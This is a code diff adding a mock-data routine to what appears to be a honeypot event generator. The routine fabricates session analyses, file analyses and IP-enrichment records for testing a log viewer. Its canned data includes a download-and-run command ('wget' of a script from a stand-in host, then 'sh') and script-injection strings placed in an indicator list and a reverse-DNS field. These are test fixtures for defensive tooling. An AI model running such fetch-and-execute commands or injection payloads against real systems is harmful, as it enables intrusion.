@@ -745,12 +745,60 @@ function devTester() {
   }
 }
 
+// What gideon adds about sessions, files and source IPs: separate events, joined by ID,
+// SHA256 and SourceIp. Texts are canned; one indicator and one host name look hostile.
+function annotate() {
+  const analysis = (risk, extra = {}) => ({
+    Status: "ok",
+    Summary: { low: "Automated probe, nothing was run.", medium: "Looked around the system after logging in.", high: "Fetched and started a script, then tried to keep access." }[risk],
+    Intent: pick(["reconnaissance", "malware delivery", "credential access"]),
+    Risk: risk,
+    Techniques: pick([["T1110"], ["T1059.004", "T1105"], ["T1082", "T1033"]]),
+    IOCs: ["hxxp://files[.]example[.]net/x.sh", "<img src=x onerror=alert(1)>"],
+    Payloads: risk === "high" ? [{ Encoding: "base64", Excerpt: "wget http://files.example.net/x.sh\u0007\nsh x.sh", Explanation: "Downloads a script and runs it." }] : [],
+    Provider: "mock",
+    Model: "mock-model",
+    Trigger: "end",
+    ...extra,
+  })
+  const base = (t, fields) => events.push({ ...EMPTY, DateTime: iso(t), Status: "Stateless", ...fields })
+  const lastSeen = new Map()
+  for (const e of [...events]) {
+    const t = Date.parse(e.DateTime)
+    if (e.SourceIp && t > (lastSeen.get(e.SourceIp) ?? 0)) lastSeen.set(e.SourceIp, t)
+    const about = { ID: e.ID, Protocol: e.Protocol, SourceIp: e.SourceIp, RemoteAddr: e.RemoteAddr, Description: e.Description }
+    const risk = pick(["low", "medium", "high"])
+    if (e.Status === "End" && (e.Protocol === "SSH" || e.Protocol === "TELNET")) {
+      base(t + 5000, { ...about, Msg: "Session analysis", Analysis: chance(0.1) ? { Status: "unavailable", IOCs: ["192[.]0[.]2[.]1"], Provider: "mock", Model: "mock-model", Trigger: "end" } : analysis(risk) })
+    } else if (e.Protocol === "HTTP" && e.Status === "Stateless" && !e.Artifact && chance(0.02)) {
+      base(t + 5000, { ...about, Msg: "Session analysis", Analysis: analysis(risk, { Trigger: "idle" }) })
+    } else if (e.Artifact) {
+      base(t + 5000, { Msg: "Artifact analysis", Artifact: e.Artifact, Analysis: analysis(risk) })
+    }
+  }
+  let n = 0
+  for (const [ip, t] of lastSeen) {
+    if (n++ % 4 === 3) continue // some addresses have none
+    base(t, {
+      Msg: "IP enrichment",
+      SourceIp: ip,
+      Enrichment: {
+        ASN: 64496 + (n % 16),
+        ASOrg: `Example Network ${n % 16}`,
+        ReverseDNS: n % 5 === 0 ? ["<script>alert(1)</script>.example.net"] : [`host-${n}.example.net`],
+        Reputation: n % 3 === 0 ? [{ Source: "example-list", Score: (n * 7) % 101, Categories: ["scanner"] }] : [],
+      },
+    })
+  }
+}
+
 campaigns()
 devTester()
 while (events.length < TARGET) {
   const a = pickActor()
   visit(a, sampleTime(a))
 }
+annotate()
 events.sort((x, y) => (x.DateTime < y.DateTime ? -1 : x.DateTime > y.DateTime ? 1 : 0))
 const live = events.filter((e) => Date.parse(e.DateTime) <= NOW)
 
